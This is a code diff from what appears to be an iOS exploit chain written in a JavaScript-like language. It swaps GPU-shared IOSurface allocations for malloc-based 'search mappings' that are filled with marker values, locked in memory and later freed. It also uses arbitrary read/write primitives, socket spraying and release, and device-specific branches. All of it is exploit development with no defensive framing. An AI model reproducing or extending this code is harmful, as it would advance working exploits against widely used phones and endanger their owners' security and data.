@@ -1158,23 +1158,8 @@
         }
       }
       let search_mappings = [];
-      let search_surfaces = [];
       for (let s = 0n; s < n_of_search_mappings; s++) {
-        // Use PurpleGfxMem for search_mapping — GPU-shared physical pages
-        let sm_dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0n, kCFTypeDictionaryKeyCallBacks, kCFTypeDictionaryValueCallBacks);
-        let sm_cfnum = CFNumberCreate(kCFAllocatorDefault, 9n, get_bigint_addr(search_mapping_size));
-        CFDictionarySetValue(sm_dict, kIOSurfaceAllocSize, sm_cfnum);
-        CFDictionarySetValue(sm_dict, create_cfstring(get_cstring("IOSurfaceMemoryRegion")), create_cfstring(get_cstring("PurpleGfxMem")));
-        let sm_surface = IOSurfaceCreate(sm_dict);
-        CFRelease(sm_dict);
-        let search_mapping_address = 0n;
-        if (sm_surface != 0n) {
-          search_mapping_address = IOSurfaceGetBaseAddress(sm_surface);
-          search_surfaces.push(sm_surface);
-        } else {
-          search_mapping_address = malloc(search_mapping_size);
-          search_surfaces.push(0n);
-        }
+        let search_mapping_address = malloc(search_mapping_size);
         for (let k = 0n; k < search_mapping_size; k += PAGE_SIZE) {
           uwrite64(search_mapping_address + k, random_marker);
         }
@@ -1232,10 +1217,7 @@
           exit(0n);
         }
         uwrite64(_marker_surface + 0x3F08n, 0x4d4c4b0000000000n + (s << 40n)); // "MLK<s>\0\0"
-        // PurpleGfxMem pages are already GPU-managed, skip surface_mlock
-        if (search_surfaces[s] == 0n) {
-          surface_mlock(search_mapping_address, search_mapping_size);
-        }
+        surface_mlock(search_mapping_address, search_mapping_size);
         // DIAG: check if IOSurfacePrefetchPages changes page content
         let post_mlock_val = uread64(search_mapping_address);
         uwrite64(_marker_surface + 0x3F50n, post_mlock_val); // DIAG: post-mlock value
@@ -1269,12 +1251,7 @@
       sockets_release();
       for (let s = 0n; s < n_of_search_mappings; s++) {
         let search_mapping_address = search_mappings.pop();
-        let sm_surf = search_surfaces.pop();
-        if (sm_surf != 0n) {
-          CFRelease(sm_surf); // PurpleGfxMem — release surface
-        } else {
-          kr = mach_vm_deallocate(mach_task_self(), search_mapping_address, search_mapping_size);
-        }
+        kr = mach_vm_deallocate(mach_task_self(), search_mapping_address, search_mapping_size);
       }
       if (is_a18_devices) {
         surface_munlock(wired_mapping, wired_mapping_size);
